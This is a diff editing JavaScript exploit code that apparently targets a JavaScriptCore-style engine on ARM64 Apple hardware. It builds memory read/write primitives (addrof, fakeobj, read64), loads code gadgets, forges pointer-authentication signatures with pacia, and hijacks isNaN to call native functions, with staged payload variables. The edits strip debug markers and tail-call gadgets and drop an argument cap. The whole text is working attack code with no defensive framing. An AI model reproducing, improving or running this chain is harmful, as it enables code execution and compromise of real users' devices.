@@ -1,9 +1,9 @@
 (() => {
-  ab = new ArrayBuffer(8);
-  u64 = new BigUint64Array(ab);
-  u32 = new Uint32Array(ab);
-  u8 = new Uint8Array(ab);
-  f64 = new Float64Array(ab);
+  const ab = new ArrayBuffer(8);
+  const u64 = new BigUint64Array(ab);
+  const u32 = new Uint32Array(ab);
+  const u8 = new Uint8Array(ab);
+  const f64 = new Float64Array(ab);
   BigInt.fromDouble = function (v) {
     f64[0] = v;
     return u64[0];
@@ -53,7 +53,7 @@
   rw_array = new BigUint64Array(0x1000);
   control_array_8 = new BigUint64Array(0x1000);
   rw_array_8 = new Uint8Array(0x1000);
-  mem = {
+  const mem = {
     addrof: undefined,
     fakeobj: undefined,
     read64: undefined,
@@ -134,13 +134,6 @@
   jsvm_isNAN_fcall_gadget = 0n;
   jsvm_isNAN_fcall_gadget2 = 0n;
   xpac_gadget = 0n;
-  set_x30_gadget = 0n;
-  tcall_RLG = 0n;
-  tcall_CRLG = 0n;
-  tcall_CSSG = 0n;
-  tcall_DSSG = 0n;
-  tcall_X0LG = 0n;
-  tcall_DG = 0n;
   stage1_js = 0n;
   stage2_js = 0n;
   thread_arg = 0n;
@@ -150,7 +143,6 @@
   let SYSLOG = 0n;
   fcall_init = function () {
     func_offsets_buffer = uread64(addrof(func_offsets_array) + 0x10n);
-    write64(func_offsets_buffer + 0x3F80n, 0x4141414141414141n); // "AAAA" - buffer read OK
     let idx = 0n;
     DLSYM = uread64(func_offsets_buffer + idx * 0x8n);
     idx += 1n;
@@ -180,39 +172,18 @@
     idx += 1n;
     xpac_gadget = uread64(func_offsets_buffer + idx * 0x8n);
     idx += 1n;
-    // Skip entries 14-18 (surface_address, kernel_base, kernel_slide, kernproc, our_proc)
-    idx = 19n;
-    set_x30_gadget = uread64(func_offsets_buffer + idx * 0x8n);
-    idx += 1n;
-    tcall_RLG = uread64(func_offsets_buffer + idx * 0x8n);
-    idx += 1n;
-    tcall_CRLG = uread64(func_offsets_buffer + idx * 0x8n);
-    idx += 1n;
-    tcall_CSSG = uread64(func_offsets_buffer + idx * 0x8n);
-    idx += 1n;
-    tcall_DSSG = uread64(func_offsets_buffer + idx * 0x8n);
-    idx += 1n;
-    tcall_X0LG = uread64(func_offsets_buffer + idx * 0x8n);
-    idx += 1n;
-    // Entry 25: tcall_DG (dispatch gadget for tcall chain)
-    tcall_DG = uread64(func_offsets_buffer + idx * 0x8n);
-    idx += 1n;
     stage1_js = uread64(js_inputs + 0x00n);
-    write64(func_offsets_buffer + 0x3F88n, 0x4242424242424242n); // "BBBB" - all entries read
     let fcall_wrapper = "";
     for (let i = 0n; i < 0x50n; i += 0x8n) {
       fcall_wrapper = uread64(jsvm_fcall_buff + i).hexPlain() + fcall_wrapper;
     }
     fcall_args_wrapper = BigInt("0x" + fcall_wrapper);
-    write64(func_offsets_buffer + 0x3F90n, 0x4343434343434343n); // "CCCC" - wrapper built
     addrof_fcall_args_wrapper = get_bigint_addr(fcall_args_wrapper);
-    write64(func_offsets_buffer + 0x3F98n, 0x4444444444444444n); // "DDDD" - addr obtained
     SYSLOG = func_resolve("syslog");
   };
   fcall = function (pc, ...args) {
     uwrite64(jsvm_fcall_pc, pc);
-    let nargs = Math.min(arguments.length - 1, 8);
-    for (let idx = 0n; idx < BigInt(nargs); idx++) {
+    for (let idx = 0n; idx < BigInt(arguments.length - 1); idx++) {
       uwrite64(jsvm_fcall_args + idx * 8n, arguments[idx + 1n]);
     }
     isNaN(fcall_args_wrapper);
@@ -221,8 +192,7 @@
   fcall_with_pacia = function (pc, ...args) {
     pc = pacia(pc.noPAC(), 0xc2d0n);
     uwrite64(jsvm_fcall_pc, pc);
-    let nargs = Math.min(arguments.length - 1, 8);
-    for (let idx = 0n; idx < BigInt(nargs); idx++) {
+    for (let idx = 0n; idx < BigInt(arguments.length - 1); idx++) {
       uwrite64(jsvm_fcall_args + idx * 8n, arguments[idx + 1n]);
     }
     isNaN(fcall_args_wrapper);
